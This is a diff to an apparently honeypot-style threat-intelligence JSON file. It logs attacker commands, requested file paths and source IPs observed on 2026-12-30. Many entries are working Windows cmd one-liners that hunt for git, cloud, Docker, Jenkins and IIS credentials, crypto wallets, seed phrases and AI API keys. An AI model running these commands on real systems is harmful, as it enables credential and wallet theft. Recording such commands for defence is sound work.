+      "command": "whoami\u0026echo NXPOOL:995c10a1\u0026echo ===NX:iis-history=== \u0026 for /r C:\\inetpub\\history %f in (applicationHost.config) do @type \"%f\" 2\u003enul | findstr /i \"password userName\"",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:9c3a7ae5\u0026for /r C:\\inetpub %f in (web.config appsettings.json application.yml application.properties settings.inc.php LocalConfiguration.php AdditionalConfiguration.php LocalSettings.php configure.php config.inc.php local.php db.php general.php config.production.json ConnectionStrings.config parameters.yml database.js server.js plugins.js) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:9ce4da83\u0026echo ===NX:user-configs=== \u0026 dir /s /b C:\\Users\\*.env C:\\Users\\*.json C:\\Users\\*.config 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:9d3cacaa\u0026for /d %u in (C:\\Users\\*) do @for %f in (\"%u\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" \"%u\\.msmtprc\" \"%u\\.mailrc\" \"%u\\.git-credentials\") do @if exist %f (echo ===NX:%f=== \u0026 type %f \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:a7eb0e8c\u0026for /d %u in (C:\\Users\\*) do @(if exist \"%u\\.jenkins\\credentials.xml\" (echo ===NX:%u\\.jenkins\\credentials.xml=== \u0026 type \"%u\\.jenkins\\credentials.xml\" \u0026 echo.) \u0026 if exist \"%u\\.jenkins\\secrets\\master.key\" (echo ===NX:%u\\.jenkins\\secrets\\master.key=== \u0026 type \"%u\\.jenkins\\secrets\\master.key\" \u0026 echo.) \u0026 if exist \"%u\\.jenkins\\secrets\\hudson.util.Secret\" (echo ===NX:%u\\.jenkins\\secrets\\hudson.util.Secret=[redacted] \u0026 certutil -encode -f \"%u\\.jenkins\\secrets\\hudson.util.Secret\" - \u0026",
+      "category": "download",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:addcba33\u0026echo ===NX:wallets-alt=== \u0026 for /d %u in (C:\\Users\\*) do @dir /s /b \"%u\\AppData\\Roaming\\atomic\\Local Storage\\leveldb\\*\" \"%u\\Documents\\Monero\\wallets\\*\" \"%u\\AppData\\Local\\Coinomi\\Coinomi\\wallets\\*\" \"%u\\AppData\\Roaming\\WalletWasabi\\Client\\Wallets\\*.json\" \"%u\\AppData\\Roaming\\com.liberty.jaxx\\IndexedDB\\*\" \"%u\\AppData\\Roaming\\Guarda\\Local Storage\\leveldb\\*\" \"%u\\AppData\\Roaming\\Ledger Live\\app.json\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:b4a5a35a\u0026echo ===NX:inetpub-tree=== \u0026 dir /s /b C:\\inetpub\\*.config C:\\inetpub\\*.json C:\\inetpub\\.env 2\u003enul \u0026 type \"C:\\inetpub\\wwwroot\\appsettings.json\" 2\u003enul \u0026 type \"C:\\inetpub\\wwwroot\\appsettings.Production.json\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:b4afe01c\u0026echo ===NX:browser=== \u0026 dir /s /b \"%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\*\" \"%LOCALAPPDATA%\\Microsoft\\Edge\\User Data\\Default\\Local Extension Settings\\*\" \"%LOCALAPPDATA%\\BraveSoftware\\Brave-Browser\\User Data\\Default\\Local Storage\\leveldb\\*\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:b52fe8be\u0026for /f \"delims=\" %f in ('findstr /s /i /m /c:\"ANTHROPIC_API_KEY\" /c:\"OPENAI_API_KEY\" /c:\"GEMINI_API_KEY\" /c:\"DEEPSEEK\" /c:\"sk-ant-\" /c:\"sk-or-v1-\" /c:\"sk-kimi-\" /c:\"xai-\" /c:\"AIza\" /c:\"hf_\" /c:\"gsk_\" /c:\"pplx-\" /c:\"vck_\" *.env \"C:\\Users\\*.env\" \"C:\\inetpub\\*.env\" *.ini \"C:\\Users\\*.ini\" \"C:\\inetpub\\*.ini\" *.json \"C:\\Users\\*.json\" \"C:\\inetpub\\*.json\" *.yml \"C:\\Users\\*.yml\" \"C:\\inetpub\\*.yml\" *.yaml \"C:\\Users\\*.yaml\" \"C:\\inetpub\\*.yaml\" *.config \"C:\\Users\\*.config\" \"C:\\inetpub\\*.config\" *.php \"C:\\Users\\*.php\" \"C:\\inetpub\\*.php\" *.py \"C:\\Users\\*.py\" \"C:\\inetpub\\*.py\" *.js \"C:\\Users\\*.js\" \"C:\\inetpub\\*.js\" *.ts \"C:\\Users\\*.ts\" \"C:\\inetpub\\*.ts\" *.txt \"C:\\Users\\*.txt\" \"C:\\inetpub\\*.txt\" *.xml \"C:\\Users\\*.xml\" \"C:\\inetpub\\*.xml\" *.properties \"C:\\Users\\*.properties\" \"C:\\inetpub\\*.properties\" *.tfvars \"C:\\Users\\*.tfvars\" \"C:\\inetpub\\*.tfvars\" *.cfg \"C:\\Users\\*.cfg\" \"C:\\inetpub\\*.cfg\" 2^\u003enul') do @(echo ===NX:%f=== \u0026 type \"%f\" \u0026",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:b66ea78c\u0026echo ===NX:appcmd=== \u0026 \"C:\\Windows\\System32\\inetsrv\\appcmd.exe\" list site 2\u003enul \u0026 \"C:\\Windows\\System32\\inetsrv\\appcmd.exe\" list apppool 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:b74c7b55\u0026echo ===NX:seeds=== \u0026 for /d %u in (C:\\Users\\*) do @dir /s /b \"%u\\Desktop\\seed*\" \"%u\\Desktop\\mnemonic*\" \"%u\\Desktop\\recovery*\" \"%u\\Desktop\\backup*\" \"%u\\Desktop\\wallet*\" \"%u\\Documents\\seed*\" \"%u\\Documents\\mnemonic*\" \"%u\\Documents\\recovery*\" \"%u\\Documents\\wallet*backup*\" \"%u\\Downloads\\seed*\" \"%u\\Downloads\\mnemonic*\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:bb71e1b0\u0026for /f \"delims=\" %f in ('findstr /s /i /m /c:\"ANTHROPIC_API_KEY\" /c:\"OPENAI_API_KEY\" /c:\"GEMINI_API_KEY\" /c:\"DEEPSEEK\" /c:\"sk-ant-\" /c:\"sk-or-v1-\" /c:\"sk-kimi-\" /c:\"xai-\" /c:\"AIza\" /c:\"hf_\" /c:\"gsk_\" /c:\"pplx-\" /c:\"vck_\" *.env \"C:\\Users\\*.env\" \"C:\\inetpub\\*.env\" *.ini \"C:\\Users\\*.ini\" \"C:\\inetpub\\*.ini\" *.json \"C:\\Users\\*.json\" \"C:\\inetpub\\*.json\" *.yml \"C:\\Users\\*.yml\" \"C:\\inetpub\\*.yml\" *.yaml \"C:\\Users\\*.yaml\" \"C:\\inetpub\\*.yaml\" *.config \"C:\\Users\\*.config\" \"C:\\inetpub\\*.config\" *.php \"C:\\Users\\*.php\" \"C:\\inetpub\\*.php\" *.py \"C:\\Users\\*.py\" \"C:\\inetpub\\*.py\" *.js \"C:\\Users\\*.js\" \"C:\\inetpub\\*.js\" *.ts \"C:\\Users\\*.ts\" \"C:\\inetpub\\*.ts\" *.txt \"C:\\Users\\*.txt\" \"C:\\inetpub\\*.txt\" *.xml \"C:\\Users\\*.xml\" \"C:\\inetpub\\*.xml\" *.properties \"C:\\Users\\*.properties\" \"C:\\inetpub\\*.properties\" *.tfvars \"C:\\Users\\*.tfvars\" \"C:\\inetpub\\*.tfvars\" *.cfg \"C:\\Users\\*.cfg\" \"C:\\inetpub\\*.cfg\" 2^\u003enul') do @(echo ===NX:%f=== \u0026 type \"%f\" \u0026",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:bcd4a2e0\u0026for /r \"%CD%\" %f in (.gitlab-ci.yml Jenkinsfile credentials.xml terraform.tfvars) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:bd56fd9c\u0026echo ===NX:applicationHost=== \u0026 type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:c5fe84d5\u0026echo ===NX:cmdkey=== \u0026 cmdkey /list 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:cb15fa8f\u0026echo ===NX:wallets-alt=== \u0026 for /d %u in (C:\\Users\\*) do @dir /s /b \"%u\\AppData\\Roaming\\atomic\\Local Storage\\leveldb\\*\" \"%u\\Documents\\Monero\\wallets\\*\" \"%u\\AppData\\Local\\Coinomi\\Coinomi\\wallets\\*\" \"%u\\AppData\\Roaming\\WalletWasabi\\Client\\Wallets\\*.json\" \"%u\\AppData\\Roaming\\com.liberty.jaxx\\IndexedDB\\*\" \"%u\\AppData\\Roaming\\Guarda\\Local Storage\\leveldb\\*\" \"%u\\AppData\\Roaming\\Ledger Live\\app.json\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:d179a761\u0026echo ===NX:reg-vnc=== \u0026 reg query \"HKLM\\SOFTWARE\\RealVNC\\WinVNC4\" /s 2\u003enul \u0026 reg query \"HKCU\\Software\\SimonTatham\\PuTTY\\Sessions\" /s 2\u003enul \u0026 reg query \"HKCU\\Software\\Martin Prikryl\\WinSCP 2\\Sessions\" /s 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:ddf9d846\u0026echo ===NX:ai-env=== \u0026 set | findstr /i \"OPENAI ANTHROPIC CLAUDE GEMINI GOOGLE_API AZURE_OPENAI AZURE_API SPEECH_KEY VISION_KEY LANGUAGE_KEY TRANSLATOR COGNITIVE MISTRAL COHERE CO_API HF_TOKEN HUGGINGFACE DEEPSEEK GROQ TOGETHER PERPLEXITY REPLICATE STABILITY ELEVEN XI_API ASSEMBLYAI FIREWORKS ANYSCALE OPENROUTER AI21 VOYAGE PINECONE WEAVIATE QDRANT LANGCHAIN LANGSMITH WANDB DATABRICKS CLOUDFLARE BASETEN MODAL RUNPOD LEPTON AWS_ACCESS AWS_SECRET\"",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:de835773\u0026echo ===NX:appcmd=== \u0026 \"C:\\Windows\\System32\\inetsrv\\appcmd.exe\" list site 2\u003enul \u0026 \"C:\\Windows\\System32\\inetsrv\\appcmd.exe\" list apppool 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:e04b9fdf\u0026echo ===NX:browser=== \u0026 dir /s /b \"%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\*\" \"%LOCALAPPDATA%\\Microsoft\\Edge\\User Data\\Default\\Local Extension Settings\\*\" \"%LOCALAPPDATA%\\BraveSoftware\\Brave-Browser\\User Data\\Default\\Local Storage\\leveldb\\*\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:e0c6b57a\u0026echo ===NX:cmdkey=== \u0026 cmdkey /list 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:e29aa109\u0026echo ===NX:inetpub-tree=== \u0026 dir /s /b C:\\inetpub\\*.config C:\\inetpub\\*.json C:\\inetpub\\.env 2\u003enul \u0026 type \"C:\\inetpub\\wwwroot\\appsettings.json\" 2\u003enul \u0026 type \"C:\\inetpub\\wwwroot\\appsettings.Production.json\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:e7fdf506\u0026echo ===NX:ai-tokens=== \u0026 for /d %u in (C:\\Users\\*) do @type \"%u\\.cache\\huggingface\\token\" 2\u003enul \u0026 type \"%u\\.replicate\\token\" 2\u003enul \u0026 type \"%u\\.aws\\credentials\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:ed938ccb\u0026for /r \"%CD%\" %f in (docker-compose.yml docker-compose.yaml appsettings.json application.yml application.properties config.json credentials.json) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:f2d52a5d\u0026echo ===NX:ext-others=== \u0026 for /d %u in (C:\\Users\\*) do @dir /b \"%u\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\bfnaelmomeimhlpmgjnjophhpkkoljpa\" 2\u003enul \u0026\u0026 echo [PHANTOM] %u \u0026 dir /b \"%u\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\hnfanknocfeofbddgcijnmhnfnkdnaad\" 2\u003enul \u0026\u0026 echo [COINBASE] %u \u0026 dir /b \"%u\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\fhbohimaelbohpjbbldcngcnapndodjp\" 2\u003enul \u0026\u0026 echo [BINANCE]",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:f32a793e\u0026echo ===NX:ai-env=== \u0026 set | findstr /i \"OPENAI ANTHROPIC CLAUDE GEMINI GOOGLE_API AZURE_OPENAI AZURE_API SPEECH_KEY VISION_KEY LANGUAGE_KEY TRANSLATOR COGNITIVE MISTRAL COHERE CO_API HF_TOKEN HUGGINGFACE DEEPSEEK GROQ TOGETHER PERPLEXITY REPLICATE STABILITY ELEVEN XI_API ASSEMBLYAI FIREWORKS ANYSCALE OPENROUTER AI21 VOYAGE PINECONE WEAVIATE QDRANT LANGCHAIN LANGSMITH WANDB DATABRICKS CLOUDFLARE BASETEN MODAL RUNPOD LEPTON AWS_ACCESS AWS_SECRET\"",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:f384c6c3\u0026for /r \"%CD%\" %f in (settings.py database.yml secrets.yml credentials.yml.enc master.key package.json .npmrc) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:f9d3d005\u0026for /r \"%CD%\" %f in (settings.inc.php LocalConfiguration.php AdditionalConfiguration.php LocalSettings.php configure.php config.inc.php local.php db.php general.php config.production.json ConnectionStrings.config parameters.yml database.js server.js plugins.js) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:fd520e4d\u0026for /f %i in ('docker ps -q 2^\u003enul') do @(echo ===NX:docker/%i=== \u0026 docker inspect --format \"{{range .Config.Env}}{{println .}}{{end}}\" %i 2\u003enul | findstr /i \"key token secret pass pwd credential auth private user host url dsn database db_ mysql postgres mongo redis amqp rabbit jdbc smtp mail aws azure gcp openai anthropic claude gemini kimi moonshot vercel api twilio stripe github gitlab slack discord supabase firebase cloudflare digitalocean shopify paypal telegram jwt session",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:fe8102c0\u0026for /d %u in (C:\\Users\\*) do @for %f in (\"%u\\.git-credentials\" \"%u\\.netrc\" \"%u\\.npmrc\" \"%u\\.pypirc\" \"%u\\.s3cfg\" \"%u\\.dockercfg\" \"%u\\.docker\\config.json\" \"%u\\.kube\\config\" \"%u\\.aws\\credentials\" \"%u\\.aws\\config\" \"%u\\.config\\gcloud\\application_default_credentials.json\" \"%u\\.config\\gh\\hosts.yml\" \"%u\\.config\\doctl\\config.yaml\") do @if exist %f (echo ===NX:%f=== \u0026 type %f \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "winrs -r:DEN-CA-01 -u:\u003choneypot\u003e\\svcbackup -p:\u003ccanary\u003e \"whoami\" \u003e C:\\Users\\Public\\w_svcbackup_DEN-CA-01.txt 2\u003e\u00261",
       "category": "discovery",
       "times_seen": 1,
@@ -124915,6 +125878,14 @@
       "last_seen": "2026-12-17"
     },
     {
+      "path": "C:\\Users\\*.env",
+      "kind": "environment and app settings",
+      "times_requested": 12,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
       "path": "C:\\WebSites\\*.env",
       "kind": "environment and app settings",
       "times_requested": 1,
@@ -124957,7 +125928,7 @@
     {
       "path": "C:\\inetpub\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 181,
+      "times_requested": 191,
       "distinct_sources": 2,
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-30"
@@ -124966,6 +125937,14 @@
       "path": "C:\\inetpub\\*.env.*",
       "kind": "environment and app settings",
       "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\inetpub\\.env",
+      "kind": "environment and app settings",
+      "times_requested": 2,
       "distinct_sources": 1,
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30"
@@ -125029,7 +126008,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\appsettings.Production.json",
       "kind": "environment and app settings",
-      "times_requested": 16,
+      "times_requested": 18,
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-30"
@@ -125037,7 +126016,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\appsettings.json",
       "kind": "environment and app settings",
-      "times_requested": 16,
+      "times_requested": 18,
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-30"
@@ -129325,15 +130304,15 @@
     {
       "path": "C:\\Windows\\System32\\inetsrv\\appcmd.exe",
       "kind": "web server configuration",
-      "times_requested": 4,
+      "times_requested": 8,
       "distinct_sources": 1,
       "first_seen": "2026-12-24",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config",
       "kind": "web server configuration",
-      "times_requested": 259,
+      "times_requested": 261,
       "distinct_sources": 2,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-30"
@@ -129405,7 +130384,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\web.config",
       "kind": "web server configuration",
-      "times_requested": 69,
+      "times_requested": 71,
       "distinct_sources": 2,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-30"
@@ -130599,7 +131578,7 @@
       "ip": "103.172.255.138",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 22,
+      "requests": 30,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -130761,7 +131740,7 @@
       "ip": "103.42.195.55",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 5,
+      "requests": 10,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -130817,7 +131796,7 @@
       "ip": "103.75.60.21",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 4,
+      "requests": 8,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -131122,7 +132101,7 @@
       "ip": "109.197.243.125",
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-30",
-      "requests": 287,
+      "requests": 296,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -131166,7 +132145,7 @@
       "ip": "110.225.249.221",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 26,
+      "requests": 32,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -131196,7 +132175,7 @@
       "ip": "110.49.7.21",
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-30",
-      "requests": 32,
+      "requests": 40,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -131555,7 +132534,7 @@
       "ip": "122.179.136.130",
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-30",
-      "requests": 305,
+      "requests": 453,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -131618,8 +132597,8 @@
     {
       "ip": "125.209.107.130",
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "requests": 3,
+      "last_seen": "2026-12-30",
+      "requests": 11,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -131652,7 +132631,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-30",
-      "requests": 18859,
+      "requests": 18975,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -132090,6 +133069,17 @@
       "source": "observed"
     },
     {
+      "ip": "144.76.131.134",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 4,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "144.76.164.169",
       "first_seen": "2026-12-17",
       "last_seen": "2026-12-20",
@@ -132209,7 +133199,7 @@
       "ip": "146.70.117.62",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-30",
-      "requests": 52931,
+      "requests": 53220,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -132598,7 +133588,7 @@
       "ip": "160.119.193.120",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 208,
+      "requests": 252,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -132909,7 +133899,7 @@
       "ip": "167.148.88.195",
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-30",
-      "requests": 127412,
+      "requests": 127844,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
@@ -133188,7 +134178,7 @@
       "ip": "173.176.147.66",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 1917,
+      "requests": 2213,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -133809,7 +134799,7 @@
       "ip": "182.70.245.224",
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-30",
-      "requests": 22,
+      "requests": 26,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -133898,7 +134888,7 @@
       "ip": "185.156.68.1",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 24,
+      "requests": 28,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -134517,7 +135507,7 @@
       "ip": "190.121.134.2",
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-30",
-      "requests": 518,
+      "requests": 597,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -134588,6 +135578,17 @@
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "190.3.81.104",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 5,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0"
       ],
       "source": "observed"
     },
@@ -134772,6 +135773,17 @@
       "first_seen": "2026-12-21",
       "last_seen": "2026-12-21",
       "requests": 3,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "193.169.176.216",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 4,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -136206,7 +137218,7 @@
       "ip": "194.51.19.81",
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-30",
-      "requests": 28,
+      "requests": 32,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -136563,6 +137575,17 @@
       "source": "observed"
     },
     {
+      "ip": "2.74.196.64",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 85,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "20.106.75.103",
       "first_seen": "2026-12-17",
       "last_seen": "2026-12-17",
@@ -136667,7 +137690,7 @@
       "ip": "200.2.161.233",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 4,
+      "requests": 5,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -136749,7 +137772,7 @@
       "ip": "201.252.29.156",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 95,
+      "requests": 106,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -137437,7 +138460,7 @@
       "ip": "211.37.175.23",
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-30",
-      "requests": 12360,
+      "requests": 13781,
       "kind": "exploit",
       "user_agents": [
         "curl/8.5.0"
@@ -138365,7 +139388,7 @@
       "ip": "42.191.30.127",
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-30",
-      "requests": 33,
+      "requests": 38,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
